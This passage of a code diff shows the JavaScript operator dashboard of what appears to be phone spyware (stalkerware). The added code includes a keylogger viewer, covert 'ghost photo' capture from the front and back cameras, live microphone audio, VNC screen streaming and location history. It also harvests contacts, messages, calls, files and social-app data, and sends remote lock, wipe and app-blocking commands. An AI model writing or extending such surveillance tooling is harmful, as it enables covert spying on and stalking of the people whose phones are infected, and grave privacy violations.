+    case 'keylogger': openSub('Keylogger', () => loadKeylogger(d.id)); break;
+    case 'files': openSub('Files', () => loadFiles(d.id)); break;
+    case 'battery': openSub('Battery Status', () => loadBattery(d.id)); break;
+    case 'wifi': openSub('Wi-Fi & Hotspot', () => loadWifi(d.id)); break;
+    case 'browser': openSub('Browser', () => loadBrowser(d.id)); break;
+    case 'telegram': openSub('Telegram', () => loadSocial(d.id, 'telegram', 'Telegram', 'tg')); break;
+    case 'instagram': openSub('Instagram', () => loadSocial(d.id, 'instagram', 'Instagram', 'ig')); break;
+    case 'tiktok': openSub('TikTok', () => loadSocial(d.id, 'tiktok', 'TikTok', 'tt')); break;
+    case 'facebook': openSub('Facebook', () => loadSocial(d.id, 'facebook', 'Facebook', 'fb')); break;
+    case 'whatsapp': openSub('WhatsApp', () => loadSocial(d.id, 'whatsapp', 'WhatsApp', 'wa')); break;
+    case 'messenger': openSub('Messenger', () => loadSocial(d.id, 'messenger', 'Messenger', 'msg')); break;
+    case 'deleted': openSub('Deleted Items', () => emptySub('Deleted Items', 'Nothing recovered yet.')); break;
+    case 'callrec': openSub('Call Recordings', () => emptySub('Call Recordings', 'No recordings yet.')); break;
+    case 'micrec': openSub('Mic Recordings', () => emptySub('Mic Recordings', 'No recordings yet.')); break;
+    case 'lock': sendCommand(d.id, 'remote_lock', {}); toast('Lock requested'); break;
+    case 'unlock': sendCommand(d.id, 'remote_unlock', {}); toast('Unlock requested'); break;
+    case 'flashlight': sendCommand(d.id, 'flashlight_toggle', {}); toast('Flashlight toggled'); break;
+    case 'airplane': sendCommand(d.id, 'airplane_toggle', {}); toast('Airplane toggled'); break;
+    case 'alarm': sendCommand(d.id, 'air_alarm', {}); toast('Alarm triggered'); break;
+    case 'wipe': sendCommand(d.id, 'data_wipe', {}); toast('Data wipe requested'); break;
+    case 'siminfo': openSub('SIM Info', () => loadSim(d.id)); break;
+    case 'simalert': openSub('SIM Alert', () => loadSocial(d.id, 'sim', 'SIM Alert', 'sim')); break;
+    case 'geo': openSub('Geofencing Alerts', () => loadGeo(d.id)); break;
+    case 'keywords': openSub('Keyword Alerts', () => loadKeywords(d.id)); break;
     default: toast('Action: ' + action);
   }
 }
 
 async function sendCommand(deviceId, command, payload){
-  try { await api(`/api/devices/${deviceId}/command`, {
-    method:'POST', body: JSON.stringify({type: command, payload})
-  }); } catch(e){ toast('Command failed: ' + e.message); }
+  if(!deviceId){ toast('No device connected'); return; }
+  try {
+    await api(`/api/devices/${deviceId}/command`, {
+      method: 'POST', body: JSON.stringify({type: command, payload})
+    });
+  } catch(e){ toast('Command failed: ' + e.message); }
 }
 
-/* ─── VNC ─────────────────────────────────────────────────── */
+/* ─── WS PER DEVICE ─────────────────────────────────────── */
+function connectWS(deviceId){
+  disconnectWS();
+  state.currentDeviceId = deviceId;
+  try {
+    state.ws = new WebSocket(WS_BASE + '/ws/dashboard?device_id=' + encodeURIComponent(deviceId));
+    state.ws.onmessage = (ev) => {
+      let msg; try { msg = JSON.parse(ev.data); } catch(e){ return; }
+      if(msg.type === 'frame'){
+        const img = $('vncFrame').querySelector('img');
+        const b64 = 'data:image/jpeg;base64,' + msg.jpeg_b64;
+        if(img) img.src = b64;
+        else $('vncFrame').innerHTML = `<img src="${b64}">`;
+      } else if(msg.type === 'snapshot' || msg.type === 'state'){
+        if(state.currentDevice){
+          state.currentDevice = { ...state.currentDevice, ...msg.state };
+          updateDevicePicker();
+          renderDetail();
+        }
+      }
+    };
+    state.ws.onclose = () => {
+      if(state.currentDeviceId === deviceId){
+        setTimeout(() => connectWS(deviceId), 3000);
+      }
+    };
+  } catch(e){}
+}
+function disconnectWS(){
+  state.currentDeviceId = null;
+  if(state.ws){ try { state.ws.close(); } catch(e){} state.ws = null; }
+}
+
+/* ─── VNC ───────────────────────────────────────────────── */
 function openVNC(deviceId){
-  state.vncDeviceId = deviceId;
-  state.vncMuted = false;
+  if(!deviceId){ toast('No device connected'); return; }
+  state.vncDeviceId = deviceId; state.vncMuted = false;
   $('vncMuteTxt').textContent = 'Mute';
-  $('vncFrame').innerHTML = '<div class="spinner"></div>';
+  $('vncMute').classList.remove('muted');
+  $('vncFrame').innerHTML = '<div class="spinner" style="border-top-color:#fff"></div>';
   show('vncView');
-  if(state.ws && state.ws.readyState === 1){
-    state.ws.send(JSON.stringify({type:'vnc_subscribe', device_id: deviceId}));
-  }
+  sendCommand(deviceId, 'vnc_start', {});
 }
 function closeVNC(){
-  if(state.vncDeviceId && state.ws && state.ws.readyState === 1){
-    state.ws.send(JSON.stringify({type:'vnc_unsubscribe', device_id: state.vncDeviceId}));
-  }
-  state.vncDeviceId = null;
-  hide('vncView');
+  if(state.vncDeviceId) sendCommand(state.vncDeviceId, 'vnc_stop', {});
+  state.vncDeviceId = null; hide('vncView');
 }
 function toggleVncMute(){
   state.vncMuted = !state.vncMuted;
   $('vncMuteTxt').textContent = state.vncMuted ? 'Unmute' : 'Mute';
-  $('vncMute').classList.toggle('on', !state.vncMuted);
+  $('vncMute').classList.toggle('muted', state.vncMuted);
   if(state.vncDeviceId) sendCommand(state.vncDeviceId, state.vncMuted ? 'vnc_mute' : 'vnc_unmute', {});
 }
-function vncCmd(cmd){
-  if(state.vncDeviceId) sendCommand(state.vncDeviceId, 'vnc_' + cmd, {});
-}
+function vncCmd(cmd){ if(state.vncDeviceId) sendCommand(state.vncDeviceId, 'vnc_' + cmd, {}); }
 
-/* ─── LIVE AUDIO ──────────────────────────────────────────── */
+/* ─── LIVE AUDIO ────────────────────────────────────────── */
 let audioWaveTimer = null;
 function openAudio(deviceId){
-  state.audioDeviceId = deviceId;
-  state.audioMuted = false;
+  if(!deviceId){ toast('No device connected'); return; }
+  state.audioDeviceId = deviceId; state.audioMuted = false;
   $('audioMuteTxt').textContent = 'Mute';
   $('audioRing').classList.remove('muted');
   $('waveform').classList.remove('muted');
   buildWaveform();
   show('audioView');
-  if(state.ws && state.ws.readyState === 1){
-    state.ws.send(JSON.stringify({type:'command', device_id: deviceId, command:'live_audio_start', payload:{}}));
-  }
+  sendCommand(deviceId, 'live_audio_start', {});
   startAudioAnimation();
 }
 function closeAudio(){
-  if(state.audioDeviceId && state.ws && state.ws.readyState === 1){
-    state.ws.send(JSON.stringify({type:'command', device_id: state.audioDeviceId, command:'live_audio_stop', payload:{}}));
-  }
-  stopAudioAnimation();
-  state.audioDeviceId = null;
-  hide('audioView');
+  if(state.audioDeviceId) sendCommand(state.audioDeviceId, 'live_audio_stop', {});
+  stopAudioAnimation(); state.audioDeviceId = null; hide('audioView');
 }
 function toggleAudioMute(){
   state.audioMuted = !state.audioMuted;
   $('audioMuteTxt').textContent = state.audioMuted ? 'Unmute' : 'Mute';
   $('audioRing').classList.toggle('muted', state.audioMuted);
   $('waveform').classList.toggle('muted', state.audioMuted);
+  $('audioMuteBtn').classList.toggle('muted', state.audioMuted);
   if(state.audioDeviceId) sendCommand(state.audioDeviceId, state.audioMuted ? 'live_audio_mute' : 'live_audio_unmute', {});
 }
 function buildWaveform(){
-  const wf = $('waveform');
-  wf.innerHTML = '';
+  const wf = $('waveform'); wf.innerHTML = '';
   for(let i = 0; i < 40; i++){
-    const b = document.createElement('div');
-    b.className = 'bar';
-    wf.appendChild(b);
+    const b = document.createElement('div'); b.className = 'bar'; wf.appendChild(b);
   }
 }
 function startAudioAnimation(){
@@ -909,59 +809,78 @@ function startAudioAnimation(){
     const bars = $('waveform').children;
     for(let i = 0; i < bars.length; i++){
       if(state.audioMuted){ bars[i].style.height = '2px'; continue; }
-      const h = 4 + Math.random() * 22;
-      bars[i].style.height = h + 'px';
+      bars[i].style.height = (4 + Math.random() * 22) + 'px';
     }
   }, 80);
 }
-function stopAudioAnimation(){
-  if(audioWaveTimer){ clearInterval(audioWaveTimer); audioWaveTimer = null; }
+function stopAudioAnimation(){ if(audioWaveTimer){ clearInterval(audioWaveTimer); audioWaveTimer = null; } }
+
+/* ─── GHOST PHOTO ───────────────────────────────────────── */
+function openGhost(deviceId){
+  if(!deviceId){ toast('No device connected'); return; }
+  state.ghostDeviceId = deviceId; state.ghostSide = 'back'; state.ghostRotation = 0;
+  $('ghostTitle').textContent = 'Ghost Photo - Back';
+  $('ghostBackBtn').classList.add('green');
+  $('ghostFrontBtn').classList.remove('green');
+  $('ghostFrame').innerHTML = '<div class="spinner" style="border-top-color:#fff"></div>';
+  show('ghostView');
+  sendCommand(deviceId, 'ghost_photo', {camera: 'back'});
+}
+function closeGhost(){ hide('ghostView'); state.ghostDeviceId = null; }
+function ghostCapture(side){
+  state.ghostSide = side; state.ghostRotation = 0;
+  $('ghostTitle').textContent = 'Ghost Photo - ' + (side === 'back' ? 'Back' : 'Front');
+  $('ghostBackBtn').classList.toggle('green', side === 'back');
+  $('ghostFrontBtn').classList.toggle('green', side === 'front');
+  $('ghostFrame').innerHTML = '<div class="spinner" style="border-top-color:#fff"></div>';
+  if(state.ghostDeviceId) sendCommand(state.ghostDeviceId, 'ghost_photo', {camera: side});
+}
+function ghostRotate(){
+  state.ghostRotation = (state.ghostRotation + 90) % 360;
+  const img = $('ghostFrame').querySelector('img');
+  if(img) img.style.transform = `rotate(${state.ghostRotation}deg)`;
+}
+function ghostRetake(){
+  $('ghostFrame').innerHTML = '<div class="spinner" style="border-top-color:#fff"></div>';
+  if(state.ghostDeviceId) sendCommand(state.ghostDeviceId, 'ghost_photo', {camera: state.ghostSide});
 }
 
-/* ─── SUB-PAGE ────────────────────────────────────────────── */
-let currentSubLoader = null;
-function openSub(title, deviceId, loader){
+/* ─── SUB PAGE ──────────────────────────────────────────── */
+function openSub(title, loader){
   $('subTitle').textContent = title;
   $('subBody').innerHTML = '<div style="padding:60px;text-align:center"><div class="spinner"></div></div>';
   $('subRight').innerHTML = '';
-  hide('detailPage'); show('subPage');
-  currentSubLoader = loader;
-  loader(deviceId);
+  hide('detailPage'); show('subPage'); loader();
 }
-function closeSub(){
-  hide('subPage'); show('detailPage');
-  $('subBody').innerHTML = '';
+function closeSub(){ hide('subPage'); show('detailPage'); $('subBody').innerHTML = ''; }
+function emptySub(title, sub){ $('subBody').innerHTML = emptyState(title, sub); }
+function emptyState(title, subtitle){
+  return `<div class="empty"><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><path d="M9.09 9a3 3 0 0 1 5.83 1c0 2-3 3-3 3"/><line x1="12" y1="17" x2="12" y2="17.01"/></svg><h3>${title}</h3><p>${subtitle}</p></div>`;
 }
 
+/* ─── CONTACTS ──────────────────────────────────────────── */
 async function loadContacts(deviceId){
   try {
     const data = await api(`/api/devices/${deviceId}/contacts`);
     const body = $('subBody'); body.innerHTML = '';
     const head = document.createElement('div');
-    head.className = 'page-head';
-    head.innerHTML = `<h2>Contacts</h2><div class="right">${data.length} <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M23 4v6h-6"/><path d="M1 20v-6h6"/><path d="M3.51 9a9 9 0 0 1 14.85-3.36L23 10"/><path d="M20.49 15a9 9 0 0 1-14.85 3.36L1 14"/></svg></div>`;
+    head.className = 'list-head';
+    head.innerHTML = `<h2>Contacts</h2><div class="count">${data.length}</div>`;
     body.appendChild(head);
-    const search = document.createElement('div');
-    search.className = 'search';
+    const search = document.createElement('div'); search.className = 'search';
     search.innerHTML = `<svg viewBox="0 0 24 24"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg><input placeholder="Search...">`;
     body.appendChild(search);
-    const listEl = document.createElement('div');
-    body.appendChild(listEl);
-    const render = (q='') => {
+    const listEl = document.createElement('div'); body.appendChild(listEl);
+    const render = (q = '') => {
       listEl.innerHTML = '';
       const ql = q.toLowerCase();
-      const filtered = data.filter(c => !q || (c.name||'').toLowerCase().includes(ql) || (c.phone||'').includes(q));
-      if(filtered.length === 0){
-        listEl.innerHTML = `<div class="empty"><svg viewBox="0 0 24 24"><circle cx="12" cy="8" r="4"/><path d="M4 20c0-4 4-6 8-6s8 2 8 6"/></svg><h3>No contacts</h3><p>Nothing captured yet.</p></div>`;
-        return;
-      }
+      const filtered = data.filter(c => !q || (c.name || '').toLowerCase().includes(ql) || (c.phone || '').includes(q));
+      if(filtered.length === 0){ listEl.innerHTML = emptyState('No contacts', 'Nothing captured yet.'); return; }
       filtered.forEach(c => {
-        const row = document.createElement('div');
-        row.className = 'contact-row';
-        const initial = (c.name || '?').slice(0,1).toUpperCase();
+        const row = document.createElement('div'); row.className = 'contact-row';
         row.innerHTML = `
-          <div class="contact-avatar">${initial}</div>
-          <div class="contact-info"><div class="n">${c.name||'Unknown'}</div><div class="p">${c.phone||''}</div></div>
+          <div class="contact-avatar">${(c.name || '?').slice(0,1).toUpperCase()}</div>
+          <div class="contact-info"><div class="n">${c.name || 'Unknown'}</div><div class="p">${c.phone || ''}</div></div>
           <div class="icon-btn call" onclick="sendCommand('${deviceId}','dial',{number:'${c.phone}'})"><svg viewBox="0 0 24 24"><path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91"/></svg></div>
           <div class="icon-btn msg" onclick="sendCommand('${deviceId}','sms',{number:'${c.phone}'})"><svg viewBox="0 0 24 24"><path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"/></svg></div>
         `;
@@ -970,11 +889,10 @@ async function loadContacts(deviceId){
     };
     search.querySelector('input').oninput = e => render(e.target.value);
     render();
-  } catch(e){
-    $('subBody').innerHTML = emptyState('No contacts', 'Nothing captured yet.');
-  }
+  } catch(e){ $('subBody').innerHTML = emptyState('No contacts', 'Nothing captured yet.'); }
 }
 
+/* ─── MESSAGES / CALLS ──────────────────────────────────── */
 async function loadMessages(deviceId){
   try {
     const data = await api(`/api/devices/${deviceId}/messages`);
@@ -982,15 +900,13 @@ async function loadMessages(deviceId){
     if(data.length === 0){ body.innerHTML = emptyState('No messages', 'Data captured when messages arrive.'); return; }
     body.innerHTML = '';
     data.forEach(m => {
-      const row = document.createElement('div');
-      row.className = 'contact-row';
-      row.innerHTML = `<div class="contact-avatar">${(m.sender||'?').slice(0,1).toUpperCase()}</div>
-        <div class="contact-info"><div class="n">${m.sender||'Unknown'}</div><div class="p">${(m.body||'').slice(0,80)}</div></div>`;
+      const row = document.createElement('div'); row.className = 'contact-row';
+      row.innerHTML = `<div class="contact-avatar">${(m.sender || '?').slice(0,1).toUpperCase()}</div>
+        <div class="contact-info"><div class="n">${m.sender || 'Unknown'}</div><div class="p">${(m.body || '').slice(0,80)}</div></div>`;
       body.appendChild(row);
     });
   } catch(e){ $('subBody').innerHTML = emptyState('No messages', 'Nothing captured yet.'); }
 }
-
 async function loadCalls(deviceId){
   try {
     const data = await api(`/api/devices/${deviceId}/calls`);
@@ -998,212 +914,351 @@ async function loadCalls(deviceId){
     if(data.length === 0){ body.innerHTML = emptyState('No call logs', 'Nothing captured yet.'); return; }
     body.innerHTML = '';
     data.forEach(c => {
-      const row = document.createElement('div');
-      row.className = 'contact-row';
-      row.innerHTML = `<div class="contact-avatar">${(c.number||'?').slice(-2)}</div>
-        <div class="contact-info"><div class="n">${c.number||'Unknown'}</div><div class="p">${c.type||''} · ${c.duration||0}s</div></div>`;
+      const row = document.createElement('div'); row.className = 'contact-row';
+      row.innerHTML = `<div class="contact-avatar">${(c.number || '?').slice(-2)}</div>
+        <div class="contact-info"><div class="n">${c.number || 'Unknown'}</div><div class="p">${c.type || ''} · ${c.duration || 0}s</div></div>`;
       body.appendChild(row);
     });
   } catch(e){ $('subBody').innerHTML = emptyState('No call logs', 'Nothing captured yet.'); }
 }
 
-async function loadGallery(deviceId, kind){
+/* ─── GALLERY ───────────────────────────────────────────── */
+async function loadGallery(deviceId){
   try {
-    const data = await api(`/api/devices/${deviceId}/gallery?kind=${kind}`);
-    const grid = document.createElement('div');
-    grid.className = 'gallery-grid';
-    if(data.length === 0){
-      $('subBody').innerHTML = emptyState(kind==='screenshot'?'No screenshots':'No photos', 'Nothing uploaded yet.');
-      return;
-    }
-    data.forEach(g => {
-      const el = document.createElement('div');
-      el.className = 'g-item';
-      el.innerHTML = `<img src="${g.thumb_url||g.full_url||''}" onerror="this.style.background='#20262f'">
-        <div class="dl"><svg viewBox="0 0 24 24"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><polyline points="7 10 12 15 17 10"/><line x1="12" y1="15" x2="12" y2="3"/></svg></div>
-        <div class="date">${(g.taken_at||'').slice(0,10)}</div>`;
-      grid.appendChild(el);
+    const photos = await api(`/api/devices/${deviceId}/gallery?kind=photo`);
+    const shots = await api(`/api/devices/${deviceId}/gallery?kind=screenshot`);
+    const body = $('subBody'); body.innerHTML = '';
+    state.galleryKind = 'photo';
+    const tabs = document.createElement('div'); tabs.className = 'gallery-tabs';
+    tabs.innerHTML = `
+      <div class="gallery-tab on" data-k="photo">Photos <span class="cnt">${photos.length}</span></div>
+      <div class="gallery-tab" data-k="screenshot">Screenshots <span class="cnt">${shots.length}</span></div>`;
+    body.appendChild(tabs);
+    const grid = document.createElement('div'); grid.className = 'gallery-grid'; body.appendChild(grid);
+    const render = (items) => {
+      grid.innerHTML = '';
+      if(!items || items.length === 0){
+        grid.innerHTML = `<div style="grid-column:1/-1">${emptyState('No items', 'Nothing uploaded yet.')}</div>`;
+        return;
+      }
+      items.forEach(g => {
+        const el = document.createElement('div'); el.className = 'g-item';
+        el.innerHTML = `<img src="${g.thumb_url || g.full_url || ''}" onerror="this.style.background='#1e242d'">
+          <div class="dl"><svg viewBox="0 0 24 24"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><polyline points="7 10 12 15 17 10"/><line x1="12" y1="15" x2="12" y2="3"/></svg></div>
+          <div class="del"><svg viewBox="0 0 24 24"><polyline points="3 6 5 6 21 6"/><path d="M19 6l-1 14a2 2 0 0 1-2 2H8a2 2 0 0 1-2-2L5 6"/></svg></div>
+          <div class="date">${(g.taken_at || '').slice(0,10)}</div>`;
+        grid.appendChild(el);
+      });
+    };
+    render(photos);
+    tabs.querySelectorAll('.gallery-tab').forEach(t => {
+      t.onclick = () => {
+        state.galleryKind = t.dataset.k;
+        tabs.querySelectorAll('.gallery-tab').forEach(x => x.classList.toggle('on', x.dataset.k === state.galleryKind));
+        render(state.galleryKind === 'photo' ? photos : shots);
+      };
     });
-    $('subBody').innerHTML = '';
-    $('subBody').appendChild(grid);
   } catch(e){ $('subBody').innerHTML = emptyState('Gallery', 'Nothing uploaded yet.'); }
 }
 
+/* ─── APP USAGE ─────────────────────────────────────────── */
 async function loadUsage(deviceId){
   try {
     const data = await api(`/api/devices/${deviceId}/usage`);
-    const body = $('subBody');
-    body.innerHTML = '';
-    const head = document.createElement('div');
-    head.className = 'page-head';
-    head.innerHTML = `<h2>App Usage</h2>`;
-    body.appendChild(head);
+    const body = $('subBody'); body.innerHTML = '';
+    const tabs = document.createElement('div'); tabs.className = 'gallery-tabs';
+    tabs.innerHTML = `<div class="gallery-tab on">Today's Usage</div><div class="gallery-tab">All Installed</div>`;
+    body.appendChild(tabs);
     if(!data || data.length === 0){ body.innerHTML += emptyState('No usage', 'Nothing captured yet.'); return; }
-    const total = data.reduce((s,x)=>s+x.seconds,0);
-    const wrap = document.createElement('div');
-    wrap.className = 'donut-wrap';
+    const total = data.reduce((s,x) => s + (x.seconds || 0), 0);
+    const colors = ['#2f7cff', '#22c55e', '#f5b800', '#ef4444', '#a855f7', '#f97316'];
+    const sorted = [...data].sort((a,b) => (b.seconds || 0) - (a.seconds || 0)).slice(0, 6);
+    const wrap = document.createElement('div'); wrap.className = 'donut-wrap';
     const hours = Math.floor(total/3600), mins = Math.floor((total%3600)/60);
+    const r = 15.9, circ = 2 * Math.PI * r;
+    let offset = 0, segs = '';
+    sorted.forEach((u, i) => {
+      const frac = (u.seconds || 0) / Math.max(total, 1);
+      const dash = frac * circ, gap = circ - dash;
+      segs += `<circle cx="21" cy="21" r="${r}" fill="none" stroke="${colors[i%colors.length]}" stroke-width="6" stroke-dasharray="${dash} ${gap}" stroke-dashoffset="${-offset}" transform="rotate(-90 21 21)"/>`;
+      offset += dash;
+    });
     wrap.innerHTML = `<div class="donut">
         <svg width="200" height="200" viewBox="0 0 42 42">
-          <circle cx="21" cy="21" r="15.9" fill="none" stroke="#20262f" stroke-width="6"/>
+          <circle cx="21" cy="21" r="${r}" fill="none" stroke="#1e242d" stroke-width="6"/>
+          ${segs}
         </svg>
         <div class="donut-center"><div class="big">${hours}h ${mins}m</div><div class="small">TOTAL SCREEN TIME</div></div>
       </div>`;
     body.appendChild(wrap);
-    data.slice(0,20).forEach(u => {
-      const row = document.createElement('div');
-      row.className = 'usage-row';
-      const h = Math.floor(u.seconds/3600), m = Math.floor((u.seconds%3600)/60);
-      const initial = (u.app_name||u.package||'?').slice(0,1).toUpperCase();
-      row.innerHTML = `<div class="usage-icon">${initial}</div>
-        <div class="usage-info"><div class="n">${u.app_name||u.package}</div><div class="p">${u.package}</div></div>
+    const legend = document.createElement('div'); legend.className = 'legend';
+    sorted.forEach((u, i) => {
+      const h = Math.floor((u.seconds || 0)/3600), m = Math.floor(((u.seconds || 0)%3600)/60);
+      const pct = Math.round(((u.seconds || 0)/Math.max(total, 1)) * 100);
+      legend.innerHTML += `<div class="li"><div class="dot" style="background:${colors[i%colors.length]}"></div>
+        <span class="name">${u.app_name || u.package || 'Unknown'}</span>
+        <span class="val">${h>0?h+'h ':''}${m}m (${pct}%)</span></div>`;
+    });
+    body.appendChild(legend);
+    sorted.forEach(u => {
+      const row = document.createElement('div'); row.className = 'usage-row';
+      const h = Math.floor((u.seconds || 0)/3600), m = Math.floor(((u.seconds || 0)%3600)/60);
+      row.innerHTML = `<div class="usage-icon">${(u.app_name || u.package || '?').slice(0,1).toUpperCase()}</div>
+        <div class="usage-info"><div class="n">${u.app_name || u.package || 'Unknown'}</div><div class="p">${u.package || ''}</div></div>
         <div class="usage-time">${h>0?h+'h ':''}${m}m</div>`;
       body.appendChild(row);
     });
   } catch(e){ $('subBody').innerHTML = emptyState('App Usage', 'Nothing captured yet.'); }
 }
 
+/* ─── LOCATION ──────────────────────────────────────────── */
+async function loadLocation(deviceId){
+  try {
+    const data = await api(`/api/devices/${deviceId}/locations`);
+    const body = $('subBody'); body.innerHTML = '';
+    if(!data || data.length === 0){ body.innerHTML = emptyState('Location', 'No location captured yet.'); return; }
+    const latest = data[0];
+    const card = document.createElement('div'); card.className = 'card';
+    card.innerHTML = `
+      <div style="width:44px;height:44px;border-radius:12px;background:#12301f;display:flex;align-items:center;justify-content:center;margin-bottom:12px">
+        <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#22c55e" stroke-width="2"><path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"/><circle cx="12" cy="10" r="3"/></svg>
+      </div>
+      <div style="font-size:15px;font-weight:700;margin-bottom:4px">Latest Location</div>
+      <div style="font-size:13px;color:#7a8696;font-family:monospace">${(latest.lat || 0).toFixed(5)}, ${(latest.lng || 0).toFixed(5)}</div>
+      <div style="font-size:11px;color:#7a8696;margin-top:2px">${(latest.ts || '').slice(0,16)}</div>
+      <a href="https://maps.google.com/?q=${latest.lat},${latest.lng}" target="_blank" style="display:block;margin-top:12px;padding:10px;background:#122344;border-radius:10px;text-align:center;font-weight:600;color:#2f7cff">Tap to open Maps</a>`;
+    body.appendChild(card);
+    const histHead = document.createElement('div'); histHead.className = 'list-head';
+    histHead.innerHTML = `<h2>Location History</h2><div class="count">${data.length}</div>`;
+    body.appendChild(histHead);
+    data.slice(0, 50).forEach(l => {
+      const row = document.createElement('div'); row.className = 'contact-row';
+      row.innerHTML = `<div class="contact-avatar">📍</div>
+        <div class="contact-info"><div class="n">${(l.lat || 0).toFixed(5)}, ${(l.lng || 0).toFixed(5)}</div>
+        <div class="p">±${Math.round(l.accuracy || 0)}m · ${(l.ts || '').slice(0,16)}</div></div>`;
+      body.appendChild(row);
+    });
+  } catch(e){ $('subBody').innerHTML = emptyState('Location', 'No location captured yet.'); }
+}
+
+/* ─── APP BLOCKER ───────────────────────────────────────── */
+async function loadBlocker(deviceId){
+  try {
+    const data = await api(`/api/devices/${deviceId}/apps`);
+    const body = $('subBody'); body.innerHTML = '';
+    const search = document.createElement('div'); search.className = 'search';
+    search.innerHTML = `<svg viewBox="0 0 24 24"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg><input placeholder="Search apps...">`;
+    body.appendChild(search);
+    const count = document.createElement('div');
+    count.style.cssText = 'padding:4px 16px 8px;font-size:12px;color:#7a8696';
+    count.textContent = data.length + ' apps';
+    body.appendChild(count);
+    const listEl = document.createElement('div'); body.appendChild(listEl);
+    const render = (q = '') => {
+      listEl.innerHTML = '';
+      const ql = q.toLowerCase();
+      const f = data.filter(a => !q || (a.name || '').toLowerCase().includes(ql) || (a.package || '').toLowerCase().includes(ql));
+      if(f.length === 0){ listEl.innerHTML = emptyState('No apps', 'Nothing installed yet.'); return; }
+      f.forEach(a => {
+        const row = document.createElement('div'); row.className = 'contact-row';
+        row.innerHTML = `<div class="contact-avatar">${(a.name || a.package || '?').slice(0,1).toUpperCase()}</div>
+          <div class="contact-info"><div class="n">${a.name || a.package || 'Unknown'}</div><div class="p">${a.package || ''}</div></div>
+          <div class="toggle ${a.blocked ? 'on' : ''}" onclick="toggleBlock('${deviceId}','${a.package}',${!a.blocked},this)"></div>`;
+        listEl.appendChild(row);
+      });
+    };
+    search.querySelector('input').oninput = e => render(e.target.value);
+    render();
+  } catch(e){ $('subBody').innerHTML = emptyState('App Blocker', 'No apps list available yet.'); }
+}
+function toggleBlock(deviceId, pkg, on, el){
+  el.classList.toggle('on', on);
+  sendCommand(deviceId, 'block_app', {package: pkg, blocked: on});
+}
+
+/* ─── KEYLOGGER ─────────────────────────────────────────── */
+async function loadKeylogger(deviceId){
+  try {
+    const data = await api(`/api/devices/${deviceId}/keylog`);
+    const body = $('subBody'); body.innerHTML = '';
+    if(!data || data.length === 0){
+      body.innerHTML = emptyState('No keystrokes captured yet', 'Keys will appear here once the device records input.');
+      return;
+    }
+    data.forEach(k => {
+      const row = document.createElement('div'); row.className = 'contact-row';
+      row.innerHTML = `<div class="contact-avatar">⌨</div>
+        <div class="contact-info"><div class="n">${k.app_package || '—'}</div><div class="p">${k.text || ''}</div></div>`;
+      body.appendChild(row);
+    });
+  } catch(e){ $('subBody').innerHTML = emptyState('Keylogger', 'Nothing captured yet.'); }
+}
+
+/* ─── FILES ─────────────────────────────────────────────── */
 async function loadFiles(deviceId){
   try {
     const data = await api(`/api/devices/${deviceId}/files`);
     const body = $('subBody'); body.innerHTML = '';
-    const search = document.createElement('div');
-    search.className = 'search';
+    const search = document.createElement('div'); search.className = 'search';
     search.innerHTML = `<svg viewBox="0 0 24 24"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg><input placeholder="Search files...">`;
     body.appendChild(search);
     if(data.length === 0){
-      body.innerHTML += `<div class="empty"><svg viewBox="0 0 24 24"><path d="M22 19a2 2 0 0 1-2 2H4a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h5l2 3h9a2 2 0 0 1 2 2z"/></svg><h3>No files found</h3><p>Tap scan to retrieve files from the device.</p><button class="btn" style="max-width:160px;margin:16px auto 0" onclick="sendCommand('${deviceId}','scan_files',{})">Scan Files</button></div>`;
+      body.innerHTML += `<div class="empty">
+        <svg viewBox="0 0 24 24"><path d="M22 19a2 2 0 0 1-2 2H4a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h5l2 3h9a2 2 0 0 1 2 2z"/></svg>
+        <h3>No files found</h3><p>Tap Scan to retrieve files from the device.</p>
+        <button style="background:#2f7cff;color:#fff;padding:12px 24px;border-radius:10px;font-weight:600;margin-top:16px" onclick="sendCommand('${deviceId}','scan_files',{})">Scan Files</button></div>`;
       return;
     }
     data.forEach(f => {
-      const row = document.createElement('div');
-      row.className = 'contact-row';
+      const row = document.createElement('div'); row.className = 'contact-row';
       row.innerHTML = `<div class="contact-avatar">📄</div>
-        <div class="contact-info"><div class="n">${f.name||'file'}</div><div class="p">${f.path||''}</div></div>`;
+        <div class="contact-info"><div class="n">${f.name || 'file'}</div><div class="p">${f.path || ''}</div></div>`;
       body.appendChild(row);
     });
   } catch(e){ $('subBody').innerHTML = emptyState('Files', 'Nothing scanned yet.'); }
 }
 
+/* ─── BATTERY ───────────────────────────────────────────── */
 async function loadBattery(deviceId){
   try {
     const b = await api(`/api/devices/${deviceId}/battery`);
+    const pct = b.level || 0;
+    const color = pct < 20 ? 'var(--red)' : pct < 50 ? 'var(--yellow)' : 'var(--green)';
     $('subBody').innerHTML = `
-      <div style="text-align:center;padding:60px 20px">
-        <div style="width:120px;height:120px;border-radius:50%;background:var(--card);margin:0 auto 24px;display:flex;flex-direction:column;align-items:center;justify-content:center">
-          <svg width="36" height="36" viewBox="0 0 24 24" fill="none" stroke="var(--red)" stroke-width="2"><rect x="3" y="8" width="16" height="10" rx="2"/><line x1="21" y1="12" x2="21" y2="14"/></svg>
-          <div style="font-size:28px;font-weight:800;color:var(--red);margin-top:6px">${b.level||'—'}%</div>
-        </div>
-        <div class="card" style="text-align:left">
-          <div class="prow"><span class="k">Battery Level</span><span class="v">${b.level||'—'}%</span></div>
